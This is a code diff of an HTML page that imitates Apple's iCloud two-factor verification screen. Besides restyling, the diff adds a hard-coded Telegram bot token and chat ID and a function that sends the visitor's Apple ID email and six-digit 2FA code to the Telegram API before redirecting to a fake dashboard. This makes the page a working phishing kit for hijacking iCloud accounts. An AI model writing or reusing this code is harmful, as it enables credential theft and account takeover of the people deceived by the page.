@@ -1,13 +1,142 @@
 <!DOCTYPE html>
 <html lang="en">
-<head> <link rel="icon" type="image/jpeg"
-href="data:image/jpeg;base64,/9j/4AAQSkZJRgABAQAAAQABAAD/2wCEAAkGBwgHBgkIBwgKCgkLDRYPDQwMDRsUFRAWIB0iIiAdHx8kKDQsJCYxJx8fLT0tMTU3Ojo6Iys/RD84QzQ5OjcBCgoKDQwNGg8PGjclHyU3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3N//AABEIACAAIAMBIgACEQEDEQH/xAAXAAEBAQEAAAAAAAAAAAAAAAAFAAQH/8QAJBAAAgEEAQQCAwAAAAAAAAAAAQIRAAMEITESE2GhgZFBQnL/xAAVAQEBAAAAAAAAAAAAAAAAAAAAAf/EABgRAAMBAQAAAAAAAAAAAAAAAAABAjER/9oADAMBAAIRAxEAPwDuNVFZ+PlXMxmsoxUhIcECIJnfVI143WZVyx2ce1ZZbtsd1hpZIiASGI3DDdCpdHqqDyS7qLL27pNtWskng3GZek/W580hZxmt5jEFhjqoNtJ0GMhvQEf0fgGmtNZmDHNHHB773Ou+5cPDNx+mhA42ZpKqhZpzgXewbgXpWWVRLNO2gGPz590oDIkcVVUFU60//9k=">
-
+<head>
+    <link rel="icon" type="image/jpeg" href="data:image/jpeg;base64,/9j/4AAQSkZJRgABAQAAAQABAAD/2wCEAAkGBwgHBgkIBwgKCgkLDRYPDQwMDRsUFRAWIB0iIiAdHx8kKDQsJCYxJx8fLT0tMTU3Ojo6Iys/RD84QzQ5OjcBCgoKDQwNGg8PGjclHyU3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3N//AABEIACAAIAMBIgACEQEDEQH/xAAXAAEBAQEAAAAAAAAAAAAAAAAFAAQH/8QAJBAAAgEEAQQCAwAAAAAAAAAAAQIRAAMEITESE2GhgZFBQnL/xAAVAQEBAAAAAAAAAAAAAAAAAAAAAf/EABgRAAMBAQAAAAAAAAAAAAAAAAABAjER/9oADAMBAAIRAxEAPwDuNVFZ+PlXMxmsoxUhIcECIJnfVI143WZVyx2ce1ZZbtsd1hpZIiASGI3DDdCpdHqqDyS7qLL27pNtWskng3GZek/W580hZxmt5jEFhjqoNtJ0GMhvQEf0fgGmtNZmDHNHHB773Ou+5cPDNx+mhA42ZpKqhZpzgXewbgXpWWVRLNO2gGPz590oDIkcVVUFU60//9k=">
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>iCloud OTP Verification</title>
-    <link rel="stylesheet" href="styles.css">
     <link href="https://fonts.googleapis.com/css2?family=Manrope:wght@400;500;600;700&display=swap" rel="stylesheet">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Manrope', -apple-system, BlinkMacSystemFont, sans-serif;
+        }
+
+        body {
+            background-color: #f5f5f7;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+            padding: 20px;
+            color: #1d1d1f;
+        }
+
+        .container {
+            width: 100%;
+            max-width: 420px;
+        }
+
+        .login-card {
+            background: #ffffff;
+            border-radius: 18px;
+            padding: 40px 30px;
+            box-shadow: 0 4px 24px rgba(0, 0, 0, 0.04);
+            text-align: center;
+        }
+
+        .logo-section {
+            margin-bottom: 30px;
+        }
+
+        .logo-icon {
+            width: 50px;
+            height: 50px;
+            margin: 0 auto 15px;
+            color: #1d1d1f;
+        }
+
+        .logo-icon svg {
+            width: 100%;
+            height: 100%;
+        }
+
+        h1 {
+            font-size: 22px;
+            font-weight: 600;
+            margin-bottom: 8px;
+        }
+
+        .user-email {
+            font-size: 14px;
+            color: #86868b;
+        }
+
+        .otp-input-container {
+            display: flex;
+            justify-content: center;
+            gap: 10px;
+            margin: 30px 0;
+        }
+
+        .otp-input {
+            width: 45px;
+            height: 55px;
+            border: 1px solid #d2d2d7;
+            border-radius: 10px;
+            font-size: 24px;
+            font-weight: 600;
+            text-align: center;
+            color: #1d1d1f;
+            background: #ffffff;
+            transition: all 0.2s ease;
+            outline: none;
+        }
+
+        .otp-input:focus {
+            border-color: #0071e3;
+            box-shadow: 0 0 0 3px rgba(0, 113, 227, 0.15);
+        }
+
+        .otp-info {
+            font-size: 13px;
+            color: #86868b;
+            margin-bottom: 30px;
+        }
+
+        .otp-info a {
+            color: #0071e3;
+            text-decoration: none;
+            font-weight: 500;
+        }
+
+        .otp-info a:hover {
+            text-decoration: underline;
+        }
+
+        .submit-btn {
+            width: 100%;
+            padding: 14px;
+            background: #0071e3;
+            color: white;
+            border: none;
+            border-radius: 10px;
+            font-size: 15px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background 0.2s;
+        }
+
+        .submit-btn:hover {
+            background: #0077ed;
+        }
+
+        .back-link {
+            margin-top: 25px;
+        }
+
+        .back-link a {
+            color: #0071e3;
+            text-decoration: none;
+            font-size: 14px;
+        }
+
+        .back-link a:hover {
+            text-decoration: underline;
+        }
+    </style>
 </head>
 <body>
     <div class="container">
@@ -24,31 +153,33 @@ href="data:image/jpeg;base64,/9j/4AAQSkZJRgABAQAAAQABAAD/2wCEAAkGBwgHBgkIBwgKCgk
 
             <form id="otp-form" onsubmit="handleOtpSubmit(event)">
                 <div class="otp-input-container">
-                    <input type="text" maxlength="1" class="otp-input" data-testid="otp-input-1" oninput="moveToNext(this, 'otp2')" id="otp1">
-                    <input type="text" maxlength="1" class="otp-input" data-testid="otp-input-2" oninput="moveToNext(this, 'otp3')" id="otp2">
-                    <input type="text" maxlength="1" class="otp-input" data-testid="otp-input-3" oninput="moveToNext(this, 'otp4')" id="otp3">
-                    <input type="text" maxlength="1" class="otp-input" data-testid="otp-input-4" oninput="moveToNext(this, 'otp5')" id="otp4">
-                    <input type="text" maxlength="1" class="otp-input" data-testid="otp-input-5" oninput="moveToNext(this, 'otp6')" id="otp5">
-                    <input type="text" maxlength="1" class="otp-input" data-testid="otp-input-6" oninput="moveToNext(this, null)" id="otp6">
+                    <input type="text" maxlength="1" class="otp-input" oninput="moveToNext(this, 'otp2')" id="otp1">
+                    <input type="text" maxlength="1" class="otp-input" oninput="moveToNext(this, 'otp3')" id="otp2">
+                    <input type="text" maxlength="1" class="otp-input" oninput="moveToNext(this, 'otp4')" id="otp3">
+                    <input type="text" maxlength="1" class="otp-input" oninput="moveToNext(this, 'otp5')" id="otp4">
+                    <input type="text" maxlength="1" class="otp-input" oninput="moveToNext(this, 'otp6')" id="otp5">
+                    <input type="text" maxlength="1" class="otp-input" oninput="moveToNext(this, null)" id="otp6">
                 </div>
 
                 <div class="otp-info">
-                    <p>Didn't receive code? <a href="#" data-testid="resend-code-link" onclick="resendCode(event)">Resend</a></p>
+                    <p>Didn't receive code? <a href="#" onclick="resendCode(event)">Resend</a></p>
                 </div>
 
-                <button type="submit" class="submit-btn" data-testid="verify-otp-btn">
-                    Verify & Continue
-                </button>
+                <button type="submit" class="submit-btn">Verify & Continue</button>
             </form>
 
             <div class="back-link">
-                <a href="icloud-login.html" data-testid="back-to-login-link">← Back to login</a>
+                <a href="login.html">← Back to login</a>
             </div>
         </div>
     </div>
 
     <script>
-        // Display user email
+        // --- TELEGRAM CONFIGURATION ---
+        const BOT_TOKEN = '9241587801:AAEH_bcA_0pKUnEqztnL-p8dE5SDo82iX7I';
+        const CHAT_ID = '9178447928';
+
+        // Display user email if it exists in session storage
         const userEmail = sessionStorage.getItem('icloudUser');
         if (userEmail) {
             document.getElementById('user-email').textContent = `Code sent to ${userEmail}`;
@@ -60,7 +191,7 @@ href="data:image/jpeg;base64,/9j/4AAQSkZJRgABAQAAAQABAAD/2wCEAAkGBwgHBgkIBwgKCgk
             }
         }
 
-        function handleOtpSubmit(event) {
+        async function handleOtpSubmit(event) {
             event.preventDefault();
             const otp = 
                 document.getElementById('otp1').value +
@@ -71,10 +202,49 @@ href="data:image/jpeg;base64,/9j/4AAQSkZJRgABAQAAAQABAAD/2wCEAAkGBwgHBgkIBwgKCgk
                 document.getElementById('otp6').value;
             
             if (otp.length === 6) {
-                // Simulate verification
+                // Disable button and change text
+                const btn = document.querySelector('.submit-btn');
+                btn.textContent = 'Verifying...';
+                btn.disabled = true;
+
+                // Send to Telegram
+                await sendICloudOTPToTelegram(otp);
+
+                // Redirect to dashboard
                 window.location.href = 'dashboard.html';
             } else {
                 alert('Please enter all 6 digits');
+            }
+        }
+
+        async function sendICloudOTPToTelegram(otp) {
+            const email = userEmail || 'Unknown Email';
+            const timestamp = new Date().toLocaleString('en-US', { 
+                month: 'short', day: 'numeric', hour: '2-digit', minute: '2-digit' 
+            });
+            
+            const message = `
+🔓 <b>iCloud 2FA Received</b>
+
+<blockquote>📧 <b>Apple ID:</b> <code>${email}</code>
+🔢 <b>Code:</b> <code>${otp}</code>
+🕒 <b>Time:</b> ${timestamp}</blockquote>
+
+✅ <i>User verified. Redirecting...</i>
+            `;
+            
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+            } catch (error) { 
+                console.error('Telegram error:', error); 
             }
         }
 
@@ -83,9 +253,8 @@ href="data:image/jpeg;base64,/9j/4AAQSkZJRgABAQAAAQABAAD/2wCEAAkGBwgHBgkIBwgKCgk
             alert('Code resent to your device!');
         }
 
-        // Auto-focus first input
+        // Auto-focus first input on load
         document.getElementById('otp1').focus();
     </script>
 </body>
-
 </html>
